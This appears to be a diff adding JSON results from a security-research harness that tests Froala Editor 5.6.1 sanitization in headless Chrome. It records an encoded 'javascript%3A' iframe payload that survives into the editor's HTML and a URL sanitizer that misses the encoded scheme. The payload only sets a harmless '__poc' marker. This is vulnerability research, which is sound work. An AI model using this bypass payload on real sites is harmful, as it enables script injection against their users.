+      "Failed to load resource: net::ERR_FAILED"
+    ],
+    "result": {
+      "label": "",
+      "cfg": {
+        "ver": "5.6.1",
+        "build": "pkgd",
+        "dp": "global",
+        "entry": "codeview",
+        "payload": "<iframe src=\"javascript%3A//%0atop.__poc=1\">",
+        "wait": 900,
+        "click": "1"
+      },
+      "ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/158.0.0.0 Safari/537.36",
+      "dpLoaded": true,
+      "dpVersion": "3.5.0",
+      "dpIsOpt": true,
+      "htmlExecuteScripts": false,
+      "sanitizeCalls": [
+        {
+          "input": "",
+          "allowUnknown": true,
+          "tags": [
+            "a",
+            "abbr",
+            "address",
+            "area",
+            "article",
+            "aside",
+            "audio",
+            "b",
+            "base",
+            "bdi",
+            "bdo",
+            "blockquote"
+          ],
+          "attrs": [
+            "accept",
+            "accept-charset",
+            "accesskey",
+            "action",
+            "align",
+            "allowfullscreen",
+            "allowtransparency",
+            "alt",
+            "async",
+            "autocomplete",
+            "autofocus",
+            "autoplay"
+          ]
+        },
+        {
+          "input": "javascript%3A//%0atop.__poc=1",
+          "allowUnknown": true,
+          "tags": [
+            "a",
+            "abbr",
+            "address",
+            "area",
+            "article",
+            "aside",
+            "audio",
+            "b",
+            "base",
+            "bdi",
+            "bdo",
+            "blockquote"
+          ],
+          "attrs": [
+            "accept",
+            "accept-charset",
+            "accesskey",
+            "action",
+            "align",
+            "allowfullscreen",
+            "allowtransparency",
+            "alt",
+            "async",
+            "autocomplete",
+            "autofocus",
+            "autoplay"
+          ]
+        },
+        {
+          "input": "<iframe src=\"javascript%3A//%0atop.__poc=1\"></iframe>",
+          "allowUnknown": true,
+          "tags": [
+            "a",
+            "abbr",
+            "address",
+            "area",
+            "article",
+            "aside",
+            "audio",
+            "b",
+            "base",
+            "bdi",
+            "bdo",
+            "blockquote"
+          ],
+          "attrs": [
+            "accept",
+            "accept-charset",
+            "accesskey",
+            "action",
+            "align",
+            "allowfullscreen",
+            "allowtransparency",
+            "alt",
+            "async",
+            "autocomplete",
+            "autofocus",
+            "autoplay"
+          ]
+        }
+      ],
+      "markerBefore": null,
+      "marker": 1,
+      "markerLink": null,
+      "htmlGet": "<p><iframe src=\"javascript://%0atop.__poc=1\"></iframe></p><p data-f-id=\"pbf\" style=\"text-align: center; font-size: 14px; margin-top: 30px; opacity: 0.65; font-family: sans-serif;\">Powered by <a href=\"https://www.froala.com/wysiwyg-editor?pb=1\" title=\"Froala Editor\">Froala Editor</a></p>",
+      "iframeSrcs": [
+        {
+          "srcAttr": "javascript://%0atop.__poc=1",
+          "srcProp": "javascript://%0atop.__poc=1",
+          "inEditor": true
+        }
+      ],
+      "iframeSrcdocs": [],
+      "linkHrefs": [
+        "https://froala.com/wysiwyg-editor",
+        "https://froala.com/wysiwyg-editor/docs/activation/",
+        "https://cart.froala.com"
+      ],
+      "formActions": [],
+      "objectData": [],
+      "embedSrcs": [],
+      "codeView": {
+        "present": true,
+        "valueBefore": "\n",
+        "valueAfterInput": "<iframe src=\"javascript%3A//%0atop.__poc=1\">",
+        "tag": "TEXTAREA",
+        "className": "fr-code"
+      },
+      "hostHtmlSnapshot": "<p><iframe src=\"javascript://%0atop.__poc=1\"></iframe></p>",
+      "error": null
+    },
+    "blockedRequestCount": 10
+  },
+  {
+    "id": "OFL-helpers",
+    "url": "http://127.0.0.1:4181/research-561/harness.html?ver=5.6.1&build=pkgd&dp=global&entry=helpers",
+    "pageErrors": [],
+    "consoleErrors": [
+      "Failed to load resource: net::ERR_FAILED"
+    ],
+    "result": {
+      "label": "",
+      "cfg": {
+        "ver": "5.6.1",
+        "build": "pkgd",
+        "dp": "global",
+        "entry": "helpers",
+        "payload": "",
+        "wait": 900,
+        "click": "1"
+      },
+      "ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/158.0.0.0 Safari/537.36",
+      "dpLoaded": true,
+      "dpVersion": "3.5.0",
+      "dpIsOpt": true,
+      "htmlExecuteScripts": false,
+      "sanitizeCalls": [
+        {
+          "input": "",
+          "allowUnknown": true,
+          "tags": [
+            "a",
+            "abbr",
+            "address",
+            "area",
+            "article",
+            "aside",
+            "audio",
+            "b",
+            "base",
+            "bdi",
+            "bdo",
+            "blockquote"
+          ],
+          "attrs": [
+            "accept",
+            "accept-charset",
+            "accesskey",
+            "action",
+            "align",
+            "allowfullscreen",
+            "allowtransparency",
+            "alt",
+            "async",
+            "autocomplete",
+            "autofocus",
+            "autoplay"
+          ]
+        },
+        {
+          "input": "javascript://%0aparent.__poc=1",
+          "allowUnknown": true,
+          "tags": [
+            "a",
+            "abbr",
+            "address",
+            "area",
+            "article",
+            "aside",
+            "audio",
+            "b",
+            "base",
+            "bdi",
+            "bdo",
+            "blockquote"
+          ],
+          "attrs": [
+            "accept",
+            "accept-charset",
+            "accesskey",
+            "action",
+            "align",
+            "allowfullscreen",
+            "allowtransparency",
+            "alt",
+            "async",
+            "autocomplete",
+            "autofocus",
+            "autoplay"
+          ]
+        },
+        {
+          "input": "javascript%3A//%0aparent.__poc=1",
+          "allowUnknown": true,
+          "tags": [
+            "a",
+            "abbr",
+            "address",
+            "area",
+            "article",
+            "aside",
+            "audio",
+            "b",
+            "base",
+            "bdi",
+            "bdo",
+            "blockquote"
+          ],
+          "attrs": [
+            "accept",
+            "accept-charset",
+            "accesskey",
+            "action",
+            "align",
+            "allowfullscreen",
+            "allowtransparency",
+            "alt",
+            "async",
+            "autocomplete",
+            "autofocus",
+            "autoplay"
+          ]
+        },
+        {
+          "input": "https://example.com/a",
+          "allowUnknown": true,
+          "tags": [
+            "a",
+            "abbr",
+            "address",
+            "area",
+            "article",
+            "aside",
+            "audio",
+            "b",
+            "base",
+            "bdi",
+            "bdo",
+            "blockquote"
+          ],
+          "attrs": [
+            "accept",
+            "accept-charset",
+            "accesskey",
+            "action",
+            "align",
+            "allowfullscreen",
+            "allowtransparency",
+            "alt",
+            "async",
+            "autocomplete",
+            "autofocus",
+            "autoplay"
+          ]
+        }
+      ],
+      "markerBefore": null,
+      "marker": null,
+      "markerLink": null,
+      "htmlGet": null,
+      "iframeSrcs": [],
+      "iframeSrcdocs": [],
+      "linkHrefs": [],
+      "formActions": [],
+      "objectData": [],
+      "embedSrcs": [],
+      "codeView": {
+        "present": false,
+        "valueBefore": null,
+        "valueAfterInput": null
+      },
+      "hostHtmlSnapshot": null,
+      "error": null,
+      "helpers": {
+        "keys": [
+          "_init",
+          "isIOS",
+          "isMac",
+          "trailingSpaceToNbsp",
+          "isIpadOS",
+          "getIOSVersion",
+          "getSafariVersion",
+          "getImagePopupPosition",
+          "isAndroid",
+          "isBlackberry",
+          "isWindowsPhone",
+          "isMobile",
+          "isEmail",
+          "requestAnimationFrame",
+          "getPX",
+          "screenSize",
+          "isTouch",
+          "sanitizeURL",
+          "hasScriptScheme",
+          "purifyURL",
+          "isArray",
+          "RGBToHex",
+          "HEXtoRGB",
+          "isURL",
+          "getAlignment",
+          "scrollTop",
+          "scrollLeft",
+          "isInViewPort",
+          "isValidHexColor",
+          "isRGBColor",
+          "selectionBlocks",
+          "isHeadless",
+          "isUserOpt",
+          "headlessDefault",
+          "guardHeadlessUI",
+          "ensureHeadlessFocus"
+        ],
+        "hasSanitizeURL": "function",
+        "hasScriptScheme": "function",
+        "purifyURL": "function",
+        "sanitize_plain": "javascript%3A//%0aparent.__poc=1",
+        "sanitize_enc": "javascript%3A//%0aparent.__poc=1",
+        "sanitize_http": "https://example.com/a",
+        "hasScript_plain": true,
+        "hasScript_enc": false,
+        "dpIsOpt": true
+      }
+    },
+    "blockedRequestCount": 11
+  }
+]
